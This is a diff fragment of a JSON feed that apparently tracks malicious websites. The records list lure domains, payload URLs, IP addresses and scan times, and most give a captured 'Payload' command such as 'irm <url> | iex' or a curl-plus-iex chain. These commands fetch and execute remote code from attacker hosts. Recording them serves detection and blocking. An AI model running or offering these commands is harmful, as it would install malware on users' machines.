+      "https://softify.lat/u/8ecec3ba"
+    ],
+    "ReportId": "cmxglitid003w0omlmsb6ofey",
+    "ScannedAt": "2026-12-09T20:43:55.759000+00:00"
+  },
+  {
+    "UrlDomain": "m.betper79.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=2577"
+    ],
+    "IP": [
+      "104.21.9.67"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=2577|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=2577|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=2577|iex"
+    ],
+    "ReportId": "cmxglfxft002n0oml7ridzs9m",
+    "ScannedAt": "2026-12-09T20:41:40.689000+00:00"
+  },
+  {
+    "UrlDomain": "flatearthfc.com",
+    "DeliveryUrl": [
+      "worktogetherr.com"
+    ],
+    "PayloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "IP": [
+      "172.67.144.253"
+    ],
+    "Related": [
+      {
+        "Value": "ehoieaeetoold.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "cmd /c \"curl -sL https://worktogetherr[.]com/OT >nul\";iex(irm ehoieaeetoold[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://worktogetherr.com/OT",
+      "https://ehoieaeetoold.com/h"
+    ],
+    "ReportId": "cmxglfumc001z0omlig6wxffn",
+    "ScannedAt": "2026-12-09T20:41:37.047000+00:00"
+  },
+  {
+    "UrlDomain": "m.odeonbet70.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=f907"
+    ],
+    "IP": [
+      "172.67.129.138"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=f907|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=f907|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=f907|iex"
+    ],
+    "ReportId": "cmxglfbpq001b0omlsii6sy8v",
+    "ScannedAt": "2026-12-09T20:41:12.568000+00:00"
+  },
+  {
+    "UrlDomain": "www.mobabuild.co",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=af0c"
+    ],
+    "IP": [
+      "116.118.0.241"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=af0c|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=af0c|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=af0c|iex"
+    ],
+    "ReportId": "cmxglesg9000r0oml9rx0wpqc",
+    "ScannedAt": "2026-12-09T20:40:47.766000+00:00"
+  },
+  {
     "UrlDomain": "m.betper79.com",
     "DeliveryUrl": [
       "umttlsche01.cc"
@@ -1730,71 +2714,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxf7ouvm01100omlvns0v56w",
     "ScannedAt": "2026-12-08T21:28:56.476000+00:00"
-  },
-  {
-    "UrlDomain": "www.diversylockers.com.mx",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "192.185.168.246"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxf6dv7e00zj0oml4t1fa4v6",
-    "ScannedAt": "2026-12-08T20:52:24.317000+00:00"
-  },
-  {
-    "UrlDomain": "gaboardidasorte.com.br",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "187.45.191.82"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxf6ds2f00ve0omlfy27ii5s",
-    "ScannedAt": "2026-12-08T20:52:20.188000+00:00"
-  },
-  {
-    "UrlDomain": "radiologiasantaimelda.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "IP": [
-      "162.241.203.101"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
-    ],
-    "ReportId": "cmxf6cmro00u90oml15w2l5wl",
-    "ScannedAt": "2026-12-08T20:51:26.714000+00:00"
   }
 ]
